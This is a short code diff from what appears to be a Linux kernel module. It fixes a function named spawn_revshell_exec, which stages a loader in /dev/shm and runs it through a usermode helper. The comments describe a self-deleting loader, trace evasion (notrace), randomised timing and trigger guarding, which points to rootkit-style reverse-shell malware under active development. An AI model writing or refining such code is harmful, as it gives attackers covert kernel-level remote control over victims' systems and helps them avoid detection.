@@ -209,8 +209,11 @@ notrace static void spawn_revshell_exec(void)
          * itself once its image is mapped, so the tmpfs copy never outlives
          * one trigger and a second trigger cannot race a stale file. */
         call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
-        msleep(500 + (get_random_u32() % 2000)); /* 0.5-2.5s jitter */
-        nch_unlink_file(tmp_path);
+        /* Removed kernel-side unlink: 0.5-2.5s msleep raced TCG execve
+         * (30+ seconds); file was gone before loader could exec (ENOENT).
+         * The loader self-unlinks after its image is mapped (per comment
+         * above). stale /dev/shm file is harmless: RAM-only, trigger_inflight
+         * prevents double-trigger. */
     }
 }
 
